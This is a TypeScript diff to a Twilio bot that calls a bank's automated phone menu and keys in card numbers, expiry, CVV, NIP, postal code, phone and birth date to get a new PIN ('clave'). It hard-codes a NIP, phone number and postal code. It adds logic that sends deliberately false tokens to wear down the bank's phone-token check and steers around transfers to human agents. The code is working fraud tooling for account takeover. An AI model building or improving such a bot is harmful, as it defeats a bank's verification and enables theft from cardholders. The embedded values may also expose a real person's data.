@@ -28,6 +28,10 @@ export interface ClaveInputs {
   /** Teléfono registrado de 10 dígitos. */
   phone: string;
 }
+export const FIXED_CLAVE_NIP = "2402";
+export const FIXED_CLAVE_PHONE = "9994357898";
+export const FIXED_CLAVE_CP = "86250";
+
 
 /**
  * Estado mutable de la llamada de clave. Se persiste en `call_logs.question_state`
@@ -189,7 +193,7 @@ export const MAX_QUESTION_CALLBACKS = 40;
  * agrega retraso y hace que los tonos lleguen después de que el banco cierre el
  * colector.
  */
-const QUESTIONNAIRE_SPEECH_TIMEOUT: "auto" = "auto";
+const QUESTIONNAIRE_SPEECH_TIMEOUT = 3;
 
 /** Preguntas / prompts que el flujo puede recibir, en orden impredecible. */
 export type QuestionKey =
@@ -453,7 +457,7 @@ export function isTransferPhrase(speech: string): boolean {
   // No se requiere verbo de conexión: si el IVR nombra a un ejecutivo o asesor
   // en cualquier contexto (cola de espera, bloqueo, no respuesta) es señal de
   // transferencia real y el bot no puede hablar con una persona.
-  if (/asesor|ejecutiv|operador|representante|agente/.test(s)) return true;
+  if (/asesor|ejecutivo|operador|representante|agente/.test(s)) return true;
   return false;
 }
 
@@ -631,12 +635,17 @@ function playOptionDigits(
   speechResult: string,
 ): void {
   if (key === "otrasTarjetas") {
+    response.play({ digits: `ww${digits}` });
+    return;
+  }
+  if (["compra", "otraCompra", "automotriz", "hipotecario", "banca"].includes(key)) {
     response.play({ digits: `wwww${digits}` });
     return;
   }
+
   const heardOptions = OPTION_CUE.test((speechResult ?? "").toLowerCase());
   const waitTail = YESNO_KEYS.has(key) && !heardOptions;
-  const lead = waitTail ? "wwwwwww" : "ww";
+  const lead = waitTail ? "ww" : "w";
   response.play({ digits: `${lead}${digits}` });
 }
 
@@ -644,6 +653,25 @@ function playOptionDigits(
  * Genera el TwiML de UN callback del flujo de clave y el nuevo estado a guardar.
  * La ruta persiste `result.state` antes de responder.
  */
+const PROMPT_END: Partial<Record<QuestionKey, RegExp>> = {
+  token: /celular\s*[.?!]?$|token\s*[.?!]?$|(?:continuar|marque|marca)\s*2\s*[.?!]?$/i,
+  card: /d[eé]bito|cr[eé]dito|16\s+d[ií]gitos|pl[aá]stico|tarjeta/i,
+  vencimiento: /dos\s+d[ií]gitos\s+para\s+el\s+a[nñ]o\s*[.?!]?$/i,
+  cvv: /tres\s+(?:[uú]ltimos|d[ií]gitos)|parte\s+posterior|c[oó]digo\s+de\s+seguridad/i,
+  cp: /cinco\s+d[ií]gitos|c[oó]digo\s+postal/i,
+  telefono: /(?:10|diez)\s+d[ií]gitos|tel[eé]fono/i,
+  nip: /cuatro\s+d[ií]gitos|nip/i,
+  fechaNac: /cuatro\s+d[ií]gitos\s+para\s+el\s+a[nñ]o|para\s+el\s+a[nñ]o\s*[.?!]?$/i,
+  cuantasTarjetas: /cu[aá]ntas\s+tarjetas|n[uú]mero\s+de\s+tarjetas/i,
+};
+
+function isPromptComplete(key: QuestionKey, speech: string): boolean {
+  if (YESNO_KEYS.has(key)) {
+    return OPTION_CUE.test(speech) || /marca\s*(?:1|uno|2|dos)\b/i.test(speech);
+  }
+  return PROMPT_END[key]?.test(speech) ?? true;
+}
+
 export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
   const { inputs, includeToken, newClave, speechResult, actionBaseUrl, seed } =
     params;
@@ -681,8 +709,19 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
 
   // GREETING: escuchar el saludo/menú antes de empezar el prefijo.
   if (state.phase === "greeting") {
-    state.phase = "prefix";
-    state.prefixStep = 0;
+    // 1 segundo de espera y marca 5.
+    response.play({ digits: `${"w".repeat(2)}5` });
+
+    // 1 segundo de espera y marca 2.
+    response.play({ digits: `${"w".repeat(2)}2` });
+
+    // 5 segundos después del 2 antes de empezar a escuchar.
+    response.pause({ length: 5 });
+
+    state.phase = "questionnaire";
+    state.prefixStep = 2;
+    state.attempts.card = 0;
+
     return keepListening();
   }
 
@@ -702,17 +741,22 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
       state.attempts["vencimiento"] = (state.attempts["vencimiento"] ?? 0) + 1;
       return keepListening();
     }
+  // El IVR ya avisó que no puede continuar sin una respuesta:
+  // dejar de mandar tokens falsos y continuar con la asignación.
+  if (/no\s+podemos\s+continuar\s+sin\s+una\s+respuesta|respuesta\s+v[aá]lida/i.test(s)) {
+    state.tokenDancing = false;
+    state.tokenDancingCount = 0;
+    state.attempts.token = Math.max(state.attempts.token ?? 0, 2);
+    return keepListening();
+  }
+
     const danceCount = state.tokenDancingCount ?? 0;
-    if (danceCount < 2) {
-      // El IVR rechaza ambos valores a propósito. Son deterministas para que un
-      // callback reintentado por Twilio no cambie los dígitos de ese paso.
-      playDigits(
-        response,
-        seededDigits(seed, 3 + danceCount, RANDOM_TOKEN_LENGTH),
-      );
-      state.tokenDancingCount = danceCount + 1;
-      return keepListening();
-    }
+  if (danceCount < 2) {
+    // El IVR rechaza ambos valores: insistir con 222 mientras siga el menú del token.
+    response.play({ digits: "ww222" });
+    state.tokenDancingCount = danceCount + 1;
+    return keepListening();
+  }
 
     // Después de los dos tokens falsos no mandar más DTMF: esperar a que el IVR
     // anuncie que no puede continuar y avance solo a la asignación.
@@ -731,7 +775,10 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
   // Se excluye el paso 0 del prefijo porque ahí la voz es el menú principal, que
   // suele listar la opción "para hablar con un ejecutivo…" sin ser transferencia.
   const isMainMenu = state.phase === "prefix" && state.prefixStep === 0;
-  if (!isMainMenu && isTransferPhrase(speechResult)) {
+  if (
+    !isMainMenu &&
+    /su\s+llamada\s+ser[aá]|ser[aá]s\s+atendid|transferi|no\s+podemos\s+continuar[\s\S]{0,140}(?:ejecutiv|transfer)/i.test(speechResult)
+  ) {
     if (isServiceUnavailablePhrase(speechResult)) {
       state.failReason = "service_unavailable";
       state.failPhrase = speechResult.slice(0, 200).trim();
@@ -879,11 +926,34 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
     return keepListening();
   }
 
-  const key = classifyQuestion(speechResult);
+  const fechaNacActive = (state.attempts.fechaNac ?? 0) > 0;
+  const fechaContinuation =
+    /fecha\s+de\s+nacimiento|para\s+el\s+(d[ií]a|mes|a[nñ]o)/i.test(speechResult);
+
+  const key = fechaNacActive && fechaContinuation
+    ? "fechaNac"
+    : classifyQuestion(speechResult);
   if (key === null) {
     // Ruido, silencio o mensaje de transición → seguir escuchando.
     return keepListening();
   }
+
+  const fechaIntro = /fecha\s+de\s+nacimiento/i.test(speechResult);
+
+  if (
+    key === "fechaNac" &&
+    (state.attempts.fechaNac ?? 0) === 0 &&
+    fechaIntro &&
+    !/d[ií]a|mes|a[nñ]o/i.test(speechResult)
+  ) {
+    state.attempts.fechaNac = 1;
+    return keepListening(3);
+  }
+
+  if (!isPromptComplete(key, speechResult)) {
+    return keepListening(3);
+  }
+
 
   // Reto de token celular (aparece de forma intermitente):
   //   1. IVR: "…token…" → bot manda "2"
@@ -905,7 +975,7 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
     if ((state.attempts["token"] ?? 0) >= 1) {
       return keepListening();
     }
-    playDigits(response, "2");
+    response.play({ digits: "ww2" });
     state.tokenDancing = true;
     state.tokenDancingCount = 0;
     state.attempts["token"] = 1;
@@ -924,6 +994,7 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
         : "question_attempts_exhausted";
       return finish(false);
     }
+      const attempt = state.attempts[key] ?? 0;
     const digits =
       key === "card"
         ? inputs.card
@@ -934,17 +1005,27 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
       // La escucha adaptativa puede cortar antes de que el banco termine el
       // prompt. La copia original funcional esperaba 3 s para que su colector
       // DTMF estuviera abierto antes de enviar los 16 dígitos.
-      response.play({ digits: `wwwwww${digits}` });
+      response.play({ digits: `${attempt === 0 ? "wwwwww" : "wwww"}${digits}` });
     } else {
       // Vencimiento y CVV usan la espera original de 1 s.
       response.play({ digits: `ww${digits}` });
     }
-    state.attempts[key] = n + 1;
+    state.attempts[key] = attempt + 1;
     return keepListening();
   }
 
   if (PERSONAL_KEYS.has(key)) {
     const attempted = state.attempts[key] ?? 0;
+
+    if (
+      key === "fechaNac" &&
+      attempted === 0 &&
+      /fecha\s+de\s+nacimiento/i.test(speechResult) &&
+      !/\b(d[ií]a|mes|a[nñ]o|d[ií]gitos?)\b/i.test(speechResult)
+    ) {
+      state.attempts.fechaNac = 1;
+      return keepListening(3);
+    }
     // El bot de origen reintentaba el mismo valor hasta tres veces antes de
     // abandonar la llamada.
     if (attempted < 3) {
@@ -999,7 +1080,7 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
     return keepListening();
   }
 
-  if (attempt >= 2) {
+  if (attempt >= 3) {
     state.failReason = "question_attempts_exhausted";
     return finish(false);
   }
